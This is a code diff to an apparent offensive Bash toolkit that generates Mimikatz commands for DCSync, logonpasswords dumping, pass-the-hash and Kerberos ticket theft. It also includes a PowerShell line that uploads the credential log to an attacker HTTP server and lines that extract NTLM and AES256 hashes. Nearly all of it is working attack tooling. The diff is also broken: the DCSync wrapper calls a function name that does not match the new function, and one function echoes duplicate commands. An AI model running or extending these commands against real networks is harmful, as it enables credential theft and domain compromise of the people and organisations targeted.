@@ -43,23 +43,7 @@ run_mimikatz_lsadump_sam() {
 }
 
 run_mimikatz_dcsync() {
-    if [[ -z "$mimikatz_log" ]]; then
-        mimikatz_log="mimikatz_dcsync.log"
-    fi
-    if [[ -z "$target_domain" ]]; then
-        echo "Target domain must be set before running Mimikatz dcsync."
-        return 1
-    fi
-    if [[ -z "$dc_host" ]]; then
-        echo "Domain controller host must be set before running Mimikatz dcsync."
-        return 1
-    fi
-    if [[ -z "$target_username" ]]; then
-        echo "Target username must be set before running Mimikatz dcsync."
-        return 1
-    fi
-    echo '.\mimikatz.exe "privilege::debug" "token::elevate" "lsadump::dcsync /domain:'"$target_domain"' /dc:'"$dc_host"' /user:'"$target_username"'" exit > '"$mimikatz_log"';'
-
+    run_dcsync_mimikatz
 }
 
 run_mimikatz_kbtickets() {
@@ -165,16 +149,23 @@ write_ntlm_hash_to_file() {
     echo "$ntlm_hash" > "$hash_file"
 }
 
-download_mimikatz() {
-    cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
+download_mimikatz() {    
+    if [[ ! -z $compile_mimikatz ]] && [[ $compile_mimikatz == "false" ]]; then
+        cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
+        cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+    else
+        build_mimikatz
+        cp "$target_build_dir/mimikatz.exe" .
+        cp "$target_build_dir/mimidrv.sys" .
+    fi
     generate_windows_download "mimikatz.exe"
-    cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
     generate_windows_download "mimidrv.sys"
 }
 
 run_mimikatz_logonpasswords() {
     prepare_mimikatz
     echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_mimidrv\" \"$mimikatz_processprotect\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
+    echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
     echo 'iwr -Uri http://'$http_ip':'$http_port'/'"$mimikatz_log"' -Infile '"$mimikatz_log"' -Method Put;'
 }
 
@@ -239,4 +230,31 @@ run_mimikatz_pth() {
         powershell_stop_parsing="--%"
     fi
     echo ".\\$mimikatz_exe_filename  $powershell_stop_parsing \"$mimikatz_privilege_debug\" \"$mimikatz_pth $mimikatz_target_username $mimikatz_target_domain $mimikatz_ntlm_hash $mimikatz_run_program\" exit"
+}
+
+perform_dcsync_mimikatz() {
+    echo "Performing DCSync with Mimikatz"
+    if [[ -z "$mimikatz_log" ]]; then
+        mimikatz_log="mimikatz.log"
+        echo "Mimikatz log filename not set, using default: $mimikatz_log"
+    fi
+    if [[ -z $domain ]]; then
+        echo "Domain must be set for DCSync."
+        return 1
+    fi
+    if [[ $domain == *"."* ]]; then
+        domain=${domain%%.*}
+    fi
+    if [[ -z $target_domain_fqdn ]]; then
+        echo "Target domain FQDN must be set for DCSync."
+        return 1
+    fi
+    if [[ -z $target_dcsync_username ]]; then
+        target_dcsync_username="krbtgt"
+        echo "Target DCSync username not set, defaulting to krbtgt."
+    fi
+    echo ".\\mimikatz.exe \"privilege::debug\" \"token::elevate\" \"lsadump::dcsync /domain:$target_domain_fqdn /user:$domain\\$target_dcsync_username\" \"exit\" > $mimikatz_log"
+    echo "\$ntlm_hash = get-content $mimikatz_log | Select-String 'NTLM:' | ForEach-Object { (\$_ -split 'NTLM:')[1].Trim() }"
+    echo "get-content $mimikatz_log | Select-String 'aes256_hmac' | ForEach-Object { if (\$_ -match \".*:\s*([a-f0-9]{64})\" ) {\$aes256_hash = \$matches[1] } }"
+
 }
